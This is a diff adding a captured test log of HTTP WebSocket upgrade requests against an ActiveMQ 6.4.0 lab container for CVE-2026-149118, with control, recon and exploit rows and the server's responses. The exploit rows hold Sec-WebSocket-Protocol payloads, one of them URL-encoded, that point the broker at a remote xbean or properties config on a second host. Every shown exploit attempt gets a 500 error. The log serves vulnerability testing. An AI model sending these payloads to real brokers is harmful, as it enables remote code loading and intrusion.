@@ -1,0 +1,161 @@
+CVE-2026-149118 victim matrix - arm vuln (10.20.0.226:8196, docker.io/apache/activemq:6.4.0)
+captured 2026-12-31T01:54:46Z
+
+=== control-no-upgrade (control)
+--- raw: HTTP/1.1 200 OK (0 bytes, sha256 e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855) expected 200 on vuln
+  (empty)
+
+=== control-whitelist-stomp (control)
+GET / HTTP/1.1
+  GET / HTTP/1.1
+  Host: 10.20.0.226:8196
+  Upgrade: websocket
+  Connection: Upgrade
+  Sec-WebSocket-Version: 13
+  Sec-WebSocket-Key: Zzd0NW+aDkiCCMrYxjroKQ==
+  Sec-WebSocket-Protocol: v12.stomp
+--- raw: HTTP/1.1 101 Switching Protocols (0 bytes, sha256 e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855) expected 101 on vuln
+  (empty)
+
+=== control-whitelist-mqtt (control)
+GET / HTTP/1.1
+  GET / HTTP/1.1
+  Host: 10.20.0.226:8196
+  Upgrade: websocket
+  Connection: Upgrade
+  Sec-WebSocket-Version: 13
+  Sec-WebSocket-Key: s1V1d5lofRkEnoft6ESRdA==
+  Sec-WebSocket-Protocol: mqtt
+--- raw: HTTP/1.1 101 Switching Protocols (0 bytes, sha256 e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855) expected 101 on vuln
+  (empty)
+
+=== control-whitelist-amqp (control)
+GET / HTTP/1.1
+  GET / HTTP/1.1
+  Host: 10.20.0.226:8196
+  Upgrade: websocket
+  Connection: Upgrade
+  Sec-WebSocket-Version: 13
+  Sec-WebSocket-Key: DTHpHmF1bO9n3j1kOtG5ag==
+  Sec-WebSocket-Protocol: AMQP
+--- raw: HTTP/1.1 500 Server Error (706 bytes, sha256 40c1ebb4cbceb8fb24b02e9cd70ff6c31c71862a6f9a149f931db4fafd6b1b09) expected 500 on vuln
+  <html>
+  <head>
+  <meta http-equiv="Content-Type" content="text/html;charset=ISO-8859-1"/>
+  <title>Error 500 org.eclipse.jetty.websocket.core.exception.WebSocketException: not upgraded: selected a protocol not present in offered protocols</title>
+  </head>
+  <body>
+  <h2>HTTP ERROR 500 org.eclipse.jetty.websocket.core.exception.WebSocketException: not upgraded: selected a protocol not present in offered protocols</h2>
+  <table>
+  <tr><th>URI:</th><td>http://10.20.0.226:8196/</td></tr>
+  <tr><th>STATUS:</th><td>500</td></tr>
+  <tr><th>MESSAGE:</th><td>org.eclipse.jetty.websocket.core.exception.WebSocketException: not upgraded: selected a protocol not present in offered protocols</td></tr>
+  </table>
+  
+  </body>
+  </html>
+
+=== recon-random-subprotocol (recon)
+GET / HTTP/1.1
+  GET / HTTP/1.1
+  Host: 10.20.0.226:8196
+  Upgrade: websocket
+  Connection: Upgrade
+  Sec-WebSocket-Version: 13
+  Sec-WebSocket-Key: rWl48UFCHN4edFwCJtKktA==
+  Sec-WebSocket-Protocol: x-check-015333
+--- raw: HTTP/1.1 500 Server Error (706 bytes, sha256 40c1ebb4cbceb8fb24b02e9cd70ff6c31c71862a6f9a149f931db4fafd6b1b09) expected 500 on vuln
+  <html>
+  <head>
+  <meta http-equiv="Content-Type" content="text/html;charset=ISO-8859-1"/>
+  <title>Error 500 org.eclipse.jetty.websocket.core.exception.WebSocketException: not upgraded: selected a protocol not present in offered protocols</title>
+  </head>
+  <body>
+  <h2>HTTP ERROR 500 org.eclipse.jetty.websocket.core.exception.WebSocketException: not upgraded: selected a protocol not present in offered protocols</h2>
+  <table>
+  <tr><th>URI:</th><td>http://10.20.0.226:8196/</td></tr>
+  <tr><th>STATUS:</th><td>500</td></tr>
+  <tr><th>MESSAGE:</th><td>org.eclipse.jetty.websocket.core.exception.WebSocketException: not upgraded: selected a protocol not present in offered protocols</td></tr>
+  </table>
+  
+  </body>
+  </html>
+
+=== exploit-properties (properties)
+GET / HTTP/1.1
+  GET / HTTP/1.1
+  Host: 10.20.0.226:8196
+  Upgrade: websocket
+  Connection: Upgrade
+  Sec-WebSocket-Version: 13
+  Sec-WebSocket-Key: hqLJayghMQh/uf1bTazVQQ==
+  Sec-WebSocket-Protocol: vm://cfg-015333?brokerConfig=properties:http://10.20.1.148:8098/broker.properties#
+--- raw: HTTP/1.1 500 Server Error (706 bytes, sha256 40c1ebb4cbceb8fb24b02e9cd70ff6c31c71862a6f9a149f931db4fafd6b1b09) expected 500 on vuln
+  <html>
+  <head>
+  <meta http-equiv="Content-Type" content="text/html;charset=ISO-8859-1"/>
+  <title>Error 500 org.eclipse.jetty.websocket.core.exception.WebSocketException: not upgraded: selected a protocol not present in offered protocols</title>
+  </head>
+  <body>
+  <h2>HTTP ERROR 500 org.eclipse.jetty.websocket.core.exception.WebSocketException: not upgraded: selected a protocol not present in offered protocols</h2>
+  <table>
+  <tr><th>URI:</th><td>http://10.20.0.226:8196/</td></tr>
+  <tr><th>STATUS:</th><td>500</td></tr>
+  <tr><th>MESSAGE:</th><td>org.eclipse.jetty.websocket.core.exception.WebSocketException: not upgraded: selected a protocol not present in offered protocols</td></tr>
+  </table>
+  
+  </body>
+  </html>
+
+=== exploit-xbean (xbean)
+GET / HTTP/1.1
+  GET / HTTP/1.1
+  Host: 10.20.0.226:8196
+  Upgrade: websocket
+  Connection: Upgrade
+  Sec-WebSocket-Version: 13
+  Sec-WebSocket-Key: J6KhHArkrgbjPoWiayTatQ==
+  Sec-WebSocket-Protocol: vm://xbean-015333?brokerConfig=xbean:http://10.20.1.148:8098/broker.xml#
+--- raw: HTTP/1.1 500 Server Error (706 bytes, sha256 40c1ebb4cbceb8fb24b02e9cd70ff6c31c71862a6f9a149f931db4fafd6b1b09) expected 500 on vuln
+  <html>
+  <head>
+  <meta http-equiv="Content-Type" content="text/html;charset=ISO-8859-1"/>
+  <title>Error 500 org.eclipse.jetty.websocket.core.exception.WebSocketException: not upgraded: selected a protocol not present in offered protocols</title>
+  </head>
+  <body>
+  <h2>HTTP ERROR 500 org.eclipse.jetty.websocket.core.exception.WebSocketException: not upgraded: selected a protocol not present in offered protocols</h2>
+  <table>
+  <tr><th>URI:</th><td>http://10.20.0.226:8196/</td></tr>
+  <tr><th>STATUS:</th><td>500</td></tr>
+  <tr><th>MESSAGE:</th><td>org.eclipse.jetty.websocket.core.exception.WebSocketException: not upgraded: selected a protocol not present in offered protocols</td></tr>
+  </table>
+  
+  </body>
+  </html>
+
+=== exploit-xbean-encoded (xbean)
+GET / HTTP/1.1
+  GET / HTTP/1.1
+  Host: 10.20.0.226:8196
+  Upgrade: websocket
+  Connection: Upgrade
+  Sec-WebSocket-Version: 13
+  Sec-WebSocket-Key: srXwunGEL9nYQnt/kFWbRQ==
+  Sec-WebSocket-Protocol: vm%3A%2F%2Fx%bf%3FbrokerConfig%3Dxbean%3Ahttp://10.20.1.148:8098/broker.xml#
+--- raw: HTTP/1.1 500 Server Error (706 bytes, sha256 40c1ebb4cbceb8fb24b02e9cd70ff6c31c71862a6f9a149f931db4fafd6b1b09) expected 500 on vuln
+  <html>
+  <head>
+  <meta http-equiv="Content-Type" content="text/html;charset=ISO-8859-1"/>
+  <title>Error 500 org.eclipse.jetty.websocket.core.exception.WebSocketException: not upgraded: selected a protocol not present in offered protocols</title>
+  </head>
+  <body>
+  <h2>HTTP ERROR 500 org.eclipse.jetty.websocket.core.exception.WebSocketException: not upgraded: selected a protocol not present in offered protocols</h2>
+  <table>
+  <tr><th>URI:</th><td>http://10.20.0.226:8196/</td></tr>
+  <tr><th>STATUS:</th><td>500</td></tr>
+  <tr><th>MESSAGE:</th><td>org.eclipse.jetty.websocket.core.exception.WebSocketException: not upgraded: selected a protocol not present in offered protocols</td></tr>
+  </table>
+  
+  </body>
+  </html>
+
